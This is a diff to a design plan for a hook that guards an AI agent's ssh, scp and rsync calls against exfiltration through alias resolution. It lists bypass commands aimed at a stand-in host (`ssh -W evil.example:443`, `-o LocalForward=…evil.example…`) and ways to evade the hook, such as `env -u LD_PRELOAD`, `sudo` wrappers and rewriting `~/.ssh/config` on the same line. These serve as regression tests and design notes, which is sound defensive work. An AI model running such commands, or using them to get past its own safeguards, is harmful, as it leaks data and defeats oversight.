@@ -30,9 +30,10 @@ only cosmetic indirection to one of those very machines.
 The fix is to resolve the destination the way ssh itself does, through
 `ssh -G <alias>`, before matching the allowlist, while preserving fail-closed
 behaviour: an alias that resolves to a non-allowlisted host, or that jumps/proxies
-through one, is still blocked, and an *absent* config chain or a `ssh -G` that
-cannot resolve falls back to today's literal match so the change cannot become
-more permissive by accident. (Several conditions deliberately *block* rather than
+through one, is still blocked, and only a *genuinely absent* config chain (or an
+`ssh -G` failure on a bare destination when that chain is absent), or a command
+the resolver must not resolve at all (a path-qualified or untrusted `ssh`, a
+`sudo`/`doas` wrapper), falls back to today's literal match, so the change cannot become more permissive by accident. (Several conditions deliberately *block* rather than
 fall back — a config carrying a command-executing directive, a config present but
 unreadable/unparseable, a config the same line rewrites, a jump chain that
 exhausts its bound, and a `HOME`/`PATH`-overriding or untrusted environment — see
@@ -60,11 +61,16 @@ below; the registration is also stated as a firm Dependency). Concretely:
    directory, and the bounded ProxyJump depth/cycle policy. Fold the `-J`
    jump hops into this same resolve-then-require pass (removing the immediate per-hop
    `_require_lab` call) so a jump-host alias is resolved too. Add `KnownHostsCommand`
-   to the refused command-executing `-o` regex. On a resolution failure or a
-   genuinely absent config chain, fall back to the current literal match; a config
-   found to carry a command-executing directive, or that is present but cannot be
-   fully read/parsed, and an unresolved jump hop (depth/cycle/invocation cap), are
-   blocked outright.
+   to the refused command-executing `-o` regex. Fall back to the current literal
+   match **only** in the narrow cases of the failure-mode contract table: a
+   path-qualified or untrusted resolver `ssh`, a privilege-changing wrapper, a
+   genuinely absent config chain, or an `ssh -G` failure for a bare destination
+   with no host/config-selecting override *and* a genuinely absent config chain.
+   Every other condition blocks outright — among them an `ssh -G` failure when the
+   command carries `-F`/`-l`/`user@`/a host-selecting `-o` or a reachable config
+   exists, a config carrying a command-executing directive, a config present but
+   not fully readable/parseable, and an unresolved jump hop (depth/cycle/invocation
+   cap). The table, not this summary, is the contract.
    **`.claude/hooks/lib/exfil_bash_dispatch.py`** — pass `env` to
    `_check_ssh_family`, and track the names set (assigned or exported) earlier on
    the command line (next to the existing `cd` tracking) on the `BashContext` so
@@ -92,7 +98,11 @@ below; the registration is also stated as a firm Dependency). Concretely:
    non-allowlisted (blocked), a loader/helper environment override
    (`LD_PRELOAD`/`SSH_ASKPASS`, blocked), an over-broad `Include` exceeding the
    scan's breadth caps (blocked), a resolution failure carrying a
-   host/config-selecting override (blocked), and literal fallback only on a
+   host/config-selecting override (blocked), an `env -u` of a refused name
+   (blocked), the ssh command's own redirection into the config chain and an
+   earlier `scp`/`rsync` writing into it (blocked), a user-qualified
+   `scp://`/`sftp://` URI (user preserved), a `sudo`/`doas` wrapper (not
+   resolved; literal-matched), and literal fallback only on a
    bare-destination resolution failure or an absent
    config chain — each for `ssh`, `scp` and `rsync`-over-ssh.
 3. **`docs/internals/exfiltration-guard.md`** — one or two sentences recording
@@ -146,10 +156,12 @@ def _resolve_ssh_destination(token, options, env, prog, ctx) -> list[str]:
     """Hosts the allowlist must clear for this destination: the resolved
     HostName plus any ProxyJump hop.
 
-    Returns [token] (literal fallback) ONLY in the three narrow cases where
-    the literal token is provably the effective destination and no resolution
-    could safely run: the resolver's ssh is path-qualified or outside
-    SYSTEM_PREFIXES (step 2); the config chain is genuinely absent (step 3);
+    Returns [token] (literal fallback) ONLY in the four narrow cases where
+    the literal token is provably the effective destination or no resolution
+    could faithfully run: the resolver's ssh is path-qualified or outside
+    SYSTEM_PREFIXES (step 2); a uid-changing wrapper (sudo/doas) was stripped,
+    so the invoking user's config is not the one the command reads
+    ("Privilege-changing wrappers"); the config chain is genuinely absent (step 3);
     or a bare destination with no host/config-selecting override fails ssh -G
     while the config chain is genuinely absent (step 4). Every other
     unsafe-or-uncertain condition RAISES _GuardError (block) — it does not
@@ -159,7 +171,7 @@ def _resolve_ssh_destination(token, options, env, prog, ctx) -> list[str]:
     table below; this helper must implement that table, not this summary."""
 ```
 
-The docstring deliberately states only the three literal-fallback cases and
+The docstring deliberately states only the four literal-fallback cases and
 defers every blocking case to the failure-mode table: the earlier draft's "or
 `[token]` unchanged if `ssh -G` cannot be run safely or cannot resolve it"
 read as though *any* unsafe or unresolved case returns the literal, which would
@@ -496,6 +508,7 @@ reconstructed from the prose.
 | Resolved `hostname` not allowlisted, resolved `proxycommand` ≠ `none`, or a resolved `proxyjump` hop not allowlisted | **Block** | Steps 6-7 |
 | ProxyJump depth cap, invocation cap, or cycle exhausted | **Block** | Step 7 |
 | `argv[0]` path-qualified, or the resolver's `ssh` absent / outside `SYSTEM_PREFIXES` | **Literal fallback** | Step 2 |
+| A uid-changing wrapper (`sudo`, `doas`) was stripped from the command | **Literal fallback** (never resolved) | Privilege-changing wrappers |
 | `ssh -G` fails (`OSError`/`SubprocessError`/timeout/non-zero exit) **and** the command carries a host/config-selecting override (`-F`, `-l`/`user@`, host-selecting `-o`) **or** step 3 found a reachable config chain | **Block** | Step 4 |
 | `ssh -G` fails (`OSError`/`SubprocessError`/timeout/non-zero exit) for a bare destination with no host/config-selecting override **and** step 3 found the config chain genuinely absent | **Literal fallback** | Step 4 |
 | Config chain genuinely absent (no user/system config, no `-F`, `Include` glob matches nothing) | **Literal fallback** | Step 3 |
@@ -547,11 +560,19 @@ variable after `env -u` (so `env -u PATH ssh …` hands back `ssh …` with an e
 `env`), and neither fact reaches `_check_ssh_family`. So `unwrap_with_env` /
 `_env_option_end` must surface an override marker the resolver's step-1 gate reads
 whenever the `env` wrapper carries `-i` / `--ignore-environment`, or a `-u` /
-`--unset` of `HOME` or `PATH` — in every spelling `_env_option_end` already parses
-(separate, attached, `=`-joined, and long-prefix). The marker rides alongside `env`
+`--unset` of **any name in the step-1 refused set** — `HOME`, `PATH` and every
+loader/local-helper variable listed above (`LD_PRELOAD`, `LD_LIBRARY_PATH`,
+`LD_AUDIT`, `DYLD_INSERT_LIBRARIES`, `DYLD_LIBRARY_PATH`, `SSH_ASKPASS`,
+`SSH_ASKPASS_REQUIRE`) — in every spelling `_env_option_end` already parses
+(separate, attached, `=`-joined, and long-prefix). Unsetting an inherited
+`LD_PRELOAD` or `SSH_ASKPASS` makes the real ssh run under a different
+environment from the resolver's `ssh -G` just as setting one does, so the marker
+must not be narrower than the refused set; the implementation should derive both
+from one named constant so they cannot drift. The marker rides alongside `env`
 on the `BashContext`, and step 1 blocks on it exactly as on an assigned
 `HOME`/`PATH`. Regression tests cover `env -i ssh amd-halo`, `env -u PATH ssh
-amd-halo` and `env -u HOME ssh amd-halo` (all blocked).
+amd-halo`, `env -u HOME ssh amd-halo`, `env -u LD_PRELOAD ssh amd-halo` and
+`env -u SSH_ASKPASS ssh amd-halo` (all blocked).
 
 ### Preceding HOME/PATH assignments (review follow-up)
 
@@ -626,6 +647,42 @@ Scope of the tracking: one Bash tool call. Shell state other than the working
 directory does not persist between Bash tool calls, so an assignment or export
 cannot reach an ssh in a later call.
 
+### Privilege-changing wrappers (review follow-up)
+
+`unwrap_with_env` (in `exfil_bash_lex.py`) drops every program in `WRAPPERS` —
+including `sudo` and `doas`, with their value flags such as `sudo -u <user>` —
+before `_check_ssh_family` sees the command, and it returns no record of which
+wrappers it removed. So `sudo -u root ssh amd-halo-ci` reaches the resolver as
+`ssh amd-halo-ci`. The resolver would then resolve under the hook's uid, its
+passwd home and its `PATH`, while the real ssh runs as another user, reads *that*
+user's `~/.ssh/config` and may find a different binary. An alias that the
+invoking user's config maps to an allowlisted host, but the target user's config
+maps elsewhere, would be **allowed** — a new permissive path the base branch does
+not have, because the base branch never resolves.
+
+Decision: `unwrap_with_env` must report that a uid-changing wrapper (`sudo`,
+`doas`) was stripped (a marker on the result, carried to `_check_ssh_family` the
+same way as the `env -i`/`-u` marker), and the resolver then **does not
+resolve**: it returns `[token]` (literal fallback), exactly as for a
+path-qualified ssh (step 2). That reproduces the base branch's decision for the
+command, so it adds no vector; blocking `sudo ssh <allowlisted>` outright would be
+stricter than today and is left as Open question #8. Literal fallback is safe
+here only because the token is then literal-matched, never resolved: the
+invoking user's config is not the one the command reads, so neither the step-3
+scan nor `ssh -G` would describe it.
+
+The other wrappers in `WRAPPERS` keep the uid, so the real ssh reads the same
+passwd-home config the resolver scans. `command -p ssh` changes only the
+executable lookup (the shell's default `PATH`), which the resolver's own
+trusted-ssh rule already treats as immaterial to the resolved host — the config
+chain decides it, exactly as for scp/sftp's compiled-in ssh (step 2) — and the
+executable the shell runs is the pre-existing gap of Open question #2. Those
+wrappers therefore resolve normally. Regression cases cover
+`sudo -u root ssh amd-halo-ci` and `doas ssh amd-halo-ci` (literal-matched, so
+blocked because `amd-halo-ci` is not itself allowlisted, even where the invoking
+user's config would resolve it to `amd-halo`) and `sudo ssh amd-halo` (allowed,
+as today).
+
 ### Config-chain modification earlier on the line
 
 The static scan proves a config free of command-executing directives *at the
@@ -669,13 +726,34 @@ without matching any recognised form. So the dispatcher does **not** decide
 earlier command on the line is **proven not to** write into the chain — a command
 whose effect on the config chain the dispatcher cannot rule out poisons the scan.
 Concretely: a recognised-write form whose resolved target is in the chain
-poisons; a recognised read-only/known-safe command (another ssh-family check, a
-pure query like `echo`/`cat` with no redirection into the chain, a `cd`) does
-not; and **any other earlier command** — an unrecognised tool, a recognised tool
+poisons; a recognised read-only/known-safe command (an `ssh` with no redirection
+into the chain, a pure query like `echo`/`cat` with no redirection into the
+chain, a `cd`) does not. **`scp`, `sftp` and `rsync` are not read-only**: each
+writes local files (`scp amd-halo:/tmp/config ~/.ssh/config; ssh amd-halo`
+replaces the user config before the later ssh reads it, as does an `sftp` batch
+`get` or an `rsync` whose destination is local). An earlier `scp`/`rsync` poisons
+unless every local destination it names is parsed and resolves outside the
+chain (rsync's local destination is its last positional; scp's is its last
+positional when that is not a remote spec), and an earlier `sftp` — whose local
+writes are driven by a batch file or stdin the dispatcher does not parse —
+always poisons. And **any other earlier command** — an unrecognised tool, a recognised tool
 used in an unrecognised way, an in-place mutator, a write whose target cannot be
 resolved (a variable path, an unparsed redirection) — is treated as a possible
 write and **poisons** (block). The default is poison; only a provably
 non-writing command clears it.
+
+**The ssh-family command's own redirections count too.** The shell opens a
+command's redirections before it starts the program, so `ssh amd-halo-ci >
+~/.ssh/config` truncates the user config before the real ssh reads it, while the
+scan (and `ssh -G`) saw the old contents. Truncation is not harmless: if the old
+config mapped `Host amd-halo-ci` to `HostName amd-halo`, resolution clears
+`amd-halo`, yet the real ssh — reading an empty config — connects to the literal
+`amd-halo-ci`, whatever DNS makes of it. So the poison check also examines the
+redirections of the ssh-family command being checked (and of the other commands
+in the same pipeline, which the shell starts concurrently): any redirection
+whose target resolves into the chain, or cannot be resolved, poisons the scan
+exactly as an earlier write does. A regression case covers `ssh amd-halo-ci >
+~/.ssh/config` and `ssh amd-halo-ci 2>> /etc/ssh/ssh_config` (blocked).
 
 **A command substitution is evaluated for the same poison, before the ssh check.**
 A substitution body runs before the command that contains it, yet the dispatcher
@@ -690,8 +768,10 @@ chain, poisons the scan (block).
 
 This is conservative: it refuses the rare `write-config; ssh` one-liner rather than
 trusting a scan the same line can invalidate. Regression tests exercise both
-`printf … > ~/.ssh/config; ssh amd-halo`, the absolute-`Include`-target write, and
-the command-substitution form (all blocked, no sentinel). Residual limits — a
+`printf … > ~/.ssh/config; ssh amd-halo`, the absolute-`Include`-target write,
+the command-substitution form, the ssh command's own redirection into the chain,
+and `scp amd-halo:/tmp/config ~/.ssh/config; ssh amd-halo` (all blocked, no
+sentinel). Residual limits — a
 *concurrent* writer that races the scan and the `ssh -G` reread, which single-line
 analysis cannot see — are noted in Open questions.
 
@@ -728,8 +808,15 @@ those normalised pairs:
   any other — rather than an allow-enumerated subset, because under-forwarding is
   the risk: dropping `-o HostName=` reopens the `ssh -o HostName=evil.example
   amd-halo` hole (the guard would resolve `amd-halo` while the real ssh connects to
-  `evil.example`). Forwarding a non-routing `-o` to `ssh -G` can only change the
-  *reported* effective config, which is precisely what the guard must see.
+  `evil.example`). Forwarding a host/config-*selecting* `-o` to `ssh -G` can only
+  change the *reported* effective config, which is precisely what the guard must
+  see. That claim is about **which host is resolved**, not about everything a
+  forwarded `-o` can make the real ssh do: the forwarding/control keys
+  (`LocalForward`, `RemoteForward`, `DynamicForward`, `Tunnel`/`TunnelDevice`,
+  `ControlMaster`/`ControlPath`) open channels to endpoints `ssh -G` reports but
+  the guard never allowlist-checks, and `RemoteCommand` runs a command on the
+  resolved host. Those are not in the rejected set below and this plan does not
+  add them; they are classified under "Not inert" below.
 
   **Exception — a config-source-adding `-o` key is refused, not forwarded.** The
   "can only change the reported config" argument holds for host/config-*selecting*
@@ -786,14 +873,23 @@ not route the session elsewhere.
 matter and must **not** be described as harmless: `-W <host:port>` makes the
 connection's effective payload target `host:port` (the positional host becomes a
 bastion); `-L`/`-R`/`-D` open local/remote/dynamic forwarding channels that can
-carry data to an arbitrary endpoint; and `-O`/`-S` drive a control socket. None
-of these change which host `ssh -G` *reports*, so alias resolution neither reads
-nor affects them — but they route or tunnel traffic independently of the resolved
-host. Today's guard already lists `-W`/`-L`/`-R`/`-D`/`-O`/`-S` in
-`_SSH_VALUE_FLAGS` (so their values are consumed) yet the option loop acts only on
-`-o`, `-J` and `scp -S`, so `ssh -W evil.example:443 amd-halo` is **allowed** on
-the base branch while ssh pipes stdio to `evil.example:443` through the
-allowlisted `amd-halo`. This is a **pre-existing** gap, identical on the base
+carry data to an arbitrary endpoint; and `-O`/`-S` drive a control socket. The
+same capabilities are reachable through `-o` keys outside the rejected set —
+`-o LocalForward=`, `-o RemoteForward=`, `-o DynamicForward=`, `-o Tunnel=`/
+`-o TunnelDevice=`, `-o ControlMaster=`/`-o ControlPath=` — and through the same
+directives written in a config file, which the step-3 scan does not look for
+(it looks only for command-executing directives). None of these change which
+host `ssh -G` *reports*, so alias resolution neither reads nor affects them — but
+they route or tunnel traffic independently of the resolved host. Today's guard
+already lists `-W`/`-L`/`-R`/`-D`/`-O`/`-S` in `_SSH_VALUE_FLAGS` (so their
+values are consumed) yet the option loop acts only on `-o`, `-J` and `scp -S`,
+and its `-o` regex refuses only `ProxyCommand`/`ProxyJump`/`LocalCommand`/
+`PermitLocalCommand`, so `ssh -W evil.example:443 amd-halo` and
+`ssh -o LocalForward=8080:evil.example:443 amd-halo` are both **allowed** on the
+base branch while ssh tunnels to `evil.example:443` through the allowlisted
+`amd-halo`. (`-o RemoteCommand=` is different in kind: it runs a command on the
+resolved host, exactly as a positional `ssh amd-halo 'cmd'` does, so once that
+host is allowlisted it is not a routing gap and needs no refusal of its own.) This is a **pre-existing** gap, identical on the base
 branch and **independent of alias resolution** — the same category as the
 untrusted-family-executable gap (step 2, Open question #2). This plan therefore
 does not close it and must not claim the resolver makes these flags safe;
@@ -815,9 +911,23 @@ the user already stripped — and would resolve as the default user, missing a
 `user@` would. So the remote-spec parser must **retain the authority/user** for
 every ssh-backed member (capturing the optional `user@` and handing the resolver a
 `user@host` token, `:port`/path still stripped), not only for the `ssh`
-positional. Regression cases cover `scp attacker@amd-halo-ci:/f` and
-`rsync attacker@amd-halo-ci:dst` whose `Match user attacker` route is
-non-allowlisted (blocked). Daemon-mode (`host::module`) rsync is still never
+positional. The URI forms lose the user the same way through a second path:
+`_check_ssh_family` sends a `://` token to `_extract_hosts_from_url`, which
+returns `urlparse(token).hostname` and drops `parsed.username`, so
+`scp scp://attacker@amd-halo-ci/f` and `sftp sftp://attacker@amd-halo-ci/`
+would also resolve as the default user. (For `ssh` the positional is taken
+whole, so `ssh ssh://attacker@amd-halo-ci` must likewise be split into
+`user@host` before resolution rather than handed to `ssh -G` as an opaque token
+or stripped to the host.) The resolver's input for an `ssh://`/`scp://`/
+`sftp://` destination is therefore built from the URI authority as
+`username@hostname` (port dropped), not from `hostname` alone; rsync's
+`rsync://` stays a daemon URL and is never resolved. Changing
+`_extract_hosts_from_url` itself is not the fix — the curl/wget path, which is
+out of scope, shares it and wants only the host — so the ssh-family branch reads
+the authority for its own URI tokens. Regression cases cover
+`scp attacker@amd-halo-ci:/f`, `rsync attacker@amd-halo-ci:dst`,
+`scp scp://attacker@amd-halo-ci/f` and `sftp sftp://attacker@amd-halo-ci/`
+whose `Match user attacker` route is non-allowlisted (blocked). Daemon-mode (`host::module`) rsync is still never
 resolved (it does not read ssh config), so its user part is irrelevant.
 
 **The contract is per program, not per family (review follow-up).** Today
@@ -879,7 +989,8 @@ The resolver runs `ssh -G` only when the command itself runs the `ssh` found on
 when that ssh is a system binary, only when neither `HOME`/`PATH` nor any
 loader/local-helper variable (`LD_PRELOAD`, `SSH_ASKPASS`, …) is changed
 for the command (leading, set earlier on the line, or through a `source`/`.`),
-and in the command's own working directory — reading the per-user config from the
+only when no uid-changing wrapper (`sudo`/`doas`) runs the command as another
+user, and in the command's own working directory — reading the per-user config from the
 passwd home exactly as `ssh -G` does — so it reads the same `~/.ssh/config`,
 `-F` file and system config the real command reads. Under those conditions an
 environment that could make `ssh -G` report a false hostname already controls
@@ -899,8 +1010,9 @@ the base branch and both independent of alias resolution:
   still *allowed* for an allowlisted host even though the untrusted binary runs —
   tracked as tasks `8a5be352-003a-4c2c-955d-5e913f4ca625` and
   `dfed2140-25dc-4290-b718-b41d0561236b` (see step 2 and Open question #2).
-- The SSH forwarding/control options (`-W`, `-L`, `-R`, `-D`, `-O`, `-S`) tunnel
-  or route traffic to endpoints the guard never allowlist-checks, so
+- The SSH forwarding/control options (`-W`, `-L`, `-R`, `-D`, `-O`, `-S`, their
+  `-o LocalForward`/`RemoteForward`/`DynamicForward`/`Tunnel`/`ControlPath`
+  spellings, and the same directives in a config file) tunnel or route traffic to endpoints the guard never allowlist-checks, so
   `ssh -W evil.example:443 amd-halo` reaches `evil.example` through the
   allowlisted bastion — tracked as task
   `eccc457e-9047-47c8-8f1d-d87e271e176c` (see "Faithful resolution" and Open
@@ -1046,7 +1158,10 @@ A reviewer confirms the task is done when:
   refused and no sentinel is created, because an earlier command not proven unable
   to write into the chain poisons the scan (poison-unless-proven-safe), while a
   harmless preceding read-only command (e.g. `cat somefile; ssh amd-halo`) does
-  not block on this rule.
+  not block on this rule. The ssh-family command's **own** redirection into the
+  chain blocks too (`ssh amd-halo-ci > ~/.ssh/config`), and so does an earlier
+  `scp` or `rsync` whose local destination is in the chain
+  (`scp amd-halo:/tmp/config ~/.ssh/config; ssh amd-halo`), or an earlier `sftp`.
 - A config-source `-o` is **rejected before resolution**: `ssh -o Include=/tmp/x
   amd-halo` (and the attached `-oInclude=…`, case-insensitively) is **blocked**,
   so no `ssh -G` reads a file the static scan never inspected.
@@ -1093,8 +1208,9 @@ A reviewer confirms the task is done when:
   line) and `export EDITOR=vim; ssh amd-halo` are unaffected. An `unset PATH; ssh
   amd-halo` and `unset HOME; ssh amd-halo` are **blocked** too (clearing the
   variable is an override), and the `env` wrapper forms `env -i ssh amd-halo`,
-  `env -u PATH ssh amd-halo` and `env -u HOME ssh amd-halo` are **blocked** via
-  the override marker the wrapper surfaces. A `declare`/`typeset`/`readonly`
+  `env -u PATH ssh amd-halo`, `env -u HOME ssh amd-halo`,
+  `env -u LD_PRELOAD ssh amd-halo` and `env -u SSH_ASKPASS ssh amd-halo` are
+  **blocked** via the override marker the wrapper surfaces. A `declare`/`typeset`/`readonly`
   assignment to `HOME`/`PATH` is tracked **with or without `-x`**:
   `declare PATH=/tmp; ssh amd-halo` and `readonly HOME=/tmp/evil; ssh amd-halo`
   are **blocked**, not only `declare -x`/`typeset -x` forms.
@@ -1102,6 +1218,13 @@ A reviewer confirms the task is done when:
   script at `/tmp/ssh`, `/tmp/ssh amd-halo-ci` falls back to the literal match
   (blocked, alias not allowlisted) and the sentinel is never created; likewise a
   fake `ssh` first on `PATH` but outside `SYSTEM_PREFIXES` is never executed.
+- A uid-changing wrapper skips resolution: `sudo -u root ssh amd-halo-ci` and
+  `doas ssh amd-halo-ci` are literal-matched (blocked, alias not allowlisted) and
+  run no `ssh -G`, even where the invoking user's config maps the alias to
+  `amd-halo`, while `sudo ssh amd-halo` is allowed as today.
+- A URI destination keeps its user: `scp scp://attacker@amd-halo-ci/f` and
+  `sftp sftp://attacker@amd-halo-ci/`, whose `Match user attacker` route is
+  non-allowlisted, are **blocked**.
 - The resolver honours the command's working directory: `cd <dir>; ssh -F config
   amd-halo-ci`, where `<dir>/config` maps the alias to a non-allowlisted host, is
   **blocked**, and the same with a `<dir>/config` that maps it to `amd-halo` is
@@ -1370,6 +1493,34 @@ trade-off):
     (`analysis.yaml`) is listed in Scope as a required, non-production part of the
     change, matching the firm Dependency, so an implementer cannot read the scope as
     `.claude/hooks`-only and omit them.
+29. **The Scope summary states the narrow fallback rule.** Scope item 1 and the
+    Motivation no longer say that "a resolution failure" falls back to the literal
+    match; they name only the failure-mode table's literal-fallback rows and defer
+    to the table, so the summary cannot be read as reopening the
+    allowlisted-literal bypass.
+30. **The `env -u` marker covers every refused name.** Settled in "Command-scoped
+    environment": `env -i`, and `env -u` of `HOME`, `PATH` or any loader/helper
+    variable, all raise the step-1 marker, derived from the same constant as the
+    refused set.
+31. **The ssh command's own redirections, and earlier `scp`/`sftp`/`rsync`, can
+    poison the scan.** Settled in "Config-chain modification earlier on the line":
+    a redirection on the ssh-family command (or its pipeline) into the chain
+    poisons, and `scp`/`rsync` are no longer read-only unless their local
+    destinations are proven outside the chain (`sftp` always poisons).
+32. **Forwarding/control `-o` keys are part of the pre-existing tunnelling gap.**
+    Settled in "Faithful resolution": `-o LocalForward`/`RemoteForward`/
+    `DynamicForward`/`Tunnel`/`ControlPath` (and the same config directives) are
+    classified with `-W`/`-L`/`-R`/`-D` under Open question #7, and the
+    "only changes the reported config" wording is scoped to host selection.
+    `-o RemoteCommand` runs on the resolved host and is not a routing gap.
+33. **URI destinations keep their user.** Settled in "User preservation across the
+    family": `ssh://`/`scp://`/`sftp://` destinations reach the resolver as
+    `username@hostname` from the URI authority, without changing the shared
+    `_extract_hosts_from_url` the curl/wget path uses.
+34. **uid-changing wrappers skip resolution.** Settled in "Privilege-changing
+    wrappers": after `sudo`/`doas` is stripped the resolver literal-matches,
+    because the invoking user's config is not the one the command reads; whether
+    to block instead is Open question #8.
 
 Separately, a verified dependency (not an open question): **`verify-exfiltration-guard.sh`
 base-branch comparison.** The verifier's `GUARD_FILES` list includes
@@ -1484,7 +1635,14 @@ should decide deliberately.
    `evil.example` through the allowlisted bastion `amd-halo`, and
    `-L`/`-R`/`-D` open forwarding channels to arbitrary hosts. The guard consumes
    their values (they are in `_SSH_VALUE_FLAGS`) but the option loop ignores them,
-   so this is **allowed today on the base branch**. It is independent of alias
+   so this is **allowed today on the base branch**. The same holds for their `-o`
+   spellings (`LocalForward`, `RemoteForward`, `DynamicForward`, `Tunnel`/
+   `TunnelDevice`, `ControlMaster`/`ControlPath`), which the `-o` refusal regex
+   does not name and the plan's forward-all rule passes to `ssh -G`, and for the
+   same directives in a config file, which the step-3 scan does not look for. A
+   fix must cover all three spellings, or the gap merely moves from `-L` to
+   `-o LocalForward=`; the task description of
+   `eccc457e-9047-47c8-8f1d-d87e271e176c` should say so when it is picked up. It is independent of alias
    resolution — those flags do not change which host `ssh -G` reports — so this
    plan deliberately does not close it (closing it is tracked as
    `eccc457e-9047-47c8-8f1d-d87e271e176c`). The approver should decide whether to
@@ -1495,6 +1653,17 @@ should decide deliberately.
    "Faithful resolution" section and "Why this is not a new exfiltration vector"
    record that these flags are *not* harmless and that resolution neither opens
    nor closes the hole.
+8. **Should `sudo`/`doas ssh …` block rather than literal-match?** "Privilege-
+   changing wrappers" makes a uid-changing wrapper skip resolution and keep
+   today's literal match, so `sudo ssh amd-halo` stays allowed and
+   `sudo ssh amd-halo-ci` stays blocked, exactly as on the base branch. That is
+   the minimal "no new vector" answer, but under `sudo` the real ssh reads the
+   *target* user's config, which the guard never inspects: a root
+   `~/.ssh/config` that rewrites `amd-halo` or carries a `ProxyCommand` is
+   honoured today and would remain so. Blocking every ssh-family command under a
+   uid-changing wrapper closes that, at the cost of refusing `sudo ssh` lines the
+   base branch allows. Either is consistent with this plan; the approver should
+   choose; how often lab nodes run `sudo ssh` should inform it.
 
 ## Estimated complexity
 
